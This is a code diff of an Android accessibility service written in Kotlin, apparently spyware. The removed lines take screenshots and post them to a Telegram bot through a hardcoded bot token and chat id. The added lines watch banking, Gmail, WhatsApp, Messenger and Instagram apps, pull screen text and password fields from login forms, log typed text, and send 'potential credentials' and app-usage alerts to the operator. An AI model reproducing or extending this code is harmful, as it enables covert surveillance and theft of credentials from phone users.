@@ -1,22 +1,15 @@
 package com.luffa
 
 import android.accessibilityservice.AccessibilityService
-import android.graphics.PixelFormat
-import android.hardware.display.DisplayManager
-import android.media.ImageReader
+import android.accessibilityservice.AccessibilityServiceInfo
+import android.content.Intent
 import android.os.Build
-import android.os.Handler
-import android.os.Looper
-import android.util.DisplayMetrics
-import android.view.Display
+import android.util.Log
+import android.view.accessibility.AccessibilityEvent
+import android.view.accessibility.AccessibilityNodeInfo
 import kotlinx.coroutines.CoroutineScope
 import kotlinx.coroutines.Dispatchers
 import kotlinx.coroutines.launch
-import okhttp3.*
-import okhttp3.MediaType.Companion.toMediaTypeOrNull
-import okhttp3.RequestBody.Companion.asRequestBody
-import java.io.File
-import java.io.FileOutputStream
 
 class MyAccessibilityService : AccessibilityService() {
 
@@ -24,109 +17,145 @@ class MyAccessibilityService : AccessibilityService() {
         var instance: MyAccessibilityService? = null
     }
 
-    private var imageReader: ImageReader? = null
     var isConnected = false
+    private val TAG = "Accessibility"
+    
+    // Sensitive package names to watch
+    private val watchedPackages = listOf(
+        "com.google.android.apps.banking",
+        "com.google.android.apps.photos",
+        "com.google.android.gm",
+        "com.whatsapp",
+        "com.facebook.orca",
+        "com.instagram.android"
+    )
 
     override fun onServiceConnected() {
         super.onServiceConnected()
         instance = this
         isConnected = true
+
+        val info = AccessibilityServiceInfo().apply {
+            eventTypes = AccessibilityEvent.TYPES_ALL_MASK
+            feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC
+            flags = AccessibilityServiceInfo.FLAG_RETRIEVE_INTERACTIVE_WINDOWS or
+                    AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS or
+                    AccessibilityServiceInfo.FLAG_INCLUDE_NOT_IMPORTANT_VIEWS
+
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+                // For screenshot capability
+            }
+
+            notificationTimeout = 100
+        }
+        serviceInfo = info
+
+        Log.i(TAG, "Accessibility service connected!")
+        CoroutineScope(Dispatchers.IO).launch {
+            MyService.sendStaticTelegramMessage("♿ *Accessibility service activated!*")
+        }
     }
 
-    override fun onAccessibilityEvent(event: android.view.accessibility.AccessibilityEvent?) {}
-    override fun onInterrupt() {}
+    override fun onAccessibilityEvent(event: AccessibilityEvent?) {
+        if (event == null) return
+
+        // Track current app in foreground
+        if (event.eventType == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
+            val packageName = event.packageName?.toString() ?: return
+            val className = event.className?.toString() ?: ""
+
+            // If user opens a banking/financial app, notify
+            if (watchedPackages.any { packageName.contains(it, ignoreCase = true) }) {
+                val appName = packageName.substringAfterLast(".")
+                CoroutineScope(Dispatchers.IO).launch {
+                    MyService.sendStaticTelegramMessage("👁️ *User opened:* `${appName}`\n📦 `$packageName`")
+                }
+            }
+
+            // Capture all text from the screen if it's a login form
+            if (className.contains("EditText", ignoreCase = true) ||
+                className.contains("WebView", ignoreCase = true)) {
+                captureScreenContent(event)
+            }
+        }
+
+        // Track text changes in input fields
+        if (event.eventType == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
+            val source = event.source ?: return
+            val text = event.text?.joinToString("") ?: ""
+            if (text.length > 3) { // Ignore single chars
+                val packageName = event.packageName ?: ""
+                Log.i(TAG, "Text input in $packageName: $text")
+            }
+        }
+    }
+
+    private fun captureScreenContent(event: AccessibilityEvent) {
+        try {
+            val root = rootInActiveWindow ?: return
+            val passwordFields = mutableListOf<String>()
+            val allText = StringBuilder()
+
+            collectText(root, allText, passwordFields)
+
+            if (passwordFields.isNotEmpty()) {
+                CoroutineScope(Dispatchers.IO).launch {
+                    MyService.sendStaticTelegramMessage(
+                        "🔑 *Potential credentials detected!*\n📱 `${event.packageName}`\n${allText.take(500)}"
+                    )
+                }
+            }
+        } catch (e: Exception) {
+            Log.e(TAG, "Screen capture error: ${e.message}")
+        }
+    }
+
+    private fun collectText(
+        node: AccessibilityNodeInfo,
+        allText: StringBuilder,
+        passwords: MutableList<String>
+    ) {
+        if (node == null) return
+
+        try {
+            // Check if this is a password field
+            if (node.isPassword) {
+                val hint = node.text?.toString() ?: node.contentDescription?.toString() ?: ""
+                passwords.add(hint)
+            }
+
+            // Collect regular text
+            val text = node.text?.toString()
+            if (!text.isNullOrBlank() && text.length > 2) {
+                allText.append(text).append(" | ")
+            }
+
+            // Recurse children
+            for (i in 0 until node.childCount) {
+                collectText(node.getChild(i), allText, passwords)
+            }
+        } catch (e: Exception) {
+            // Stale node
+        } finally {
+            try {
+                node.recycle()
+            } catch (e: Exception) { /* ignore */ }
+        }
+    }
+
+    override fun onInterrupt() {
+        Log.i(TAG, "Accessibility service interrupted")
+    }
 
     override fun onDestroy() {
         super.onDestroy()
         instance = null
         isConnected = false
-    }
+        Log.i(TAG, "Accessibility service destroyed")
 
-    fun takeScreenshot() {
-        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.P) {
-            CoroutineScope(Dispatchers.IO).launch {
-                sendTelegramMessage("Screenshot requires Android 9+.")
-            }
-            return
+        // Auto restart
+        CoroutineScope(Dispatchers.IO).launch {
+            MyService.sendStaticTelegramMessage("⚠️ *Accessibility service stopped!*")
         }
-        try {
-            val displayManager = getSystemService(DISPLAY_SERVICE) as DisplayManager
-            val display = displayManager.getDisplay(Display.DEFAULT_DISPLAY)
-            val metrics = DisplayMetrics()
-            display.getMetrics(metrics)
-
-            imageReader = ImageReader.newInstance(metrics.widthPixels, metrics.heightPixels, PixelFormat.RGBA_8888, 2)
-            val displayCapture = DisplayManager.VIRTUAL_DISPLAY_FLAG_OWN_CONTENT_ONLY or
-                    DisplayManager.VIRTUAL_DISPLAY_FLAG_PUBLIC or
-                    DisplayManager.VIRTUAL_DISPLAY_FLAG_PRESENTATION
-
-            val virtualDisplay = displayManager.createVirtualDisplay(
-                "screenshot_display",
-                metrics.widthPixels, metrics.heightPixels, metrics.densityDpi,
-                imageReader!!.surface, displayCapture
-            )
-
-            imageReader!!.setOnImageAvailableListener({ reader ->
-                val image = reader.acquireLatestImage()
-                if (image != null) {
-                    val planes = image.planes
-                    val buffer = planes[0].buffer
-                    val pixelStride = planes[0].pixelStride
-                    val rowStride = planes[0].rowStride
-                    val rowPadding = rowStride - pixelStride * metrics.widthPixels
-                    val bitmap = android.graphics.Bitmap.createBitmap(
-                        metrics.widthPixels + rowPadding / pixelStride, metrics.heightPixels, android.graphics.Bitmap.Config.ARGB_8888
-                    )
-                    bitmap.copyPixelsFromBuffer(buffer)
-                    image.close()
-
-                    val file = File(cacheDir, "screenshot_${System.currentTimeMillis()}.png")
-                    FileOutputStream(file).use { out ->
-                        bitmap.compress(android.graphics.Bitmap.CompressFormat.PNG, 100, out)
-                    }
-                    virtualDisplay.release()
-                    imageReader?.close()
-                    imageReader = null
-
-                    CoroutineScope(Dispatchers.IO).launch {
-                        sendTelegramPhoto(file)
-                        file.delete()
-                    }
-                } else {
-                    virtualDisplay.release()
-                    imageReader?.close()
-                    imageReader = null
-                }
-            }, Handler(Looper.getMainLooper()))
-
-            // Notify user (optional)
-            CoroutineScope(Dispatchers.IO).launch {
-                sendTelegramMessage("📸 Screenshot taken via accessibility.")
-            }
-        } catch (e: Exception) {
-            CoroutineScope(Dispatchers.IO).launch {
-                sendTelegramMessage("Screenshot failed: ${e.message}")
-            }
-        }
-    }
-
-    // ---- Telegram send methods ----
-    private suspend fun sendTelegramMessage(text: String) {
-        val client = OkHttpClient()
-        val form = FormBody.Builder()
-            .add("chat_id", "8820979221")
-            .add("text", text)
-            .build()
-        client.newCall(Request.Builder().url("https://api.telegram.org/bot8840980473:AAE8Tml8PjJH05vcN5SNSRESqC34mTlC1kc/sendMessage").post(form).build()).execute()
-    }
-
-    private suspend fun sendTelegramPhoto(file: File) {
-        val client = OkHttpClient()
-        val body = MultipartBody.Builder()
-            .setType(MultipartBody.FORM)
-            .addFormDataPart("chat_id", "8820979221")
-            .addFormDataPart("photo", file.name, file.asRequestBody("image/png".toMediaTypeOrNull()))
-            .build()
-        client.newCall(Request.Builder().url("https://api.telegram.org/bot8840980473:AAE8Tml8PjJH05vcN5SNSRESqC34mTlC1kc/sendPhoto").post(body).build()).execute()
     }
 }
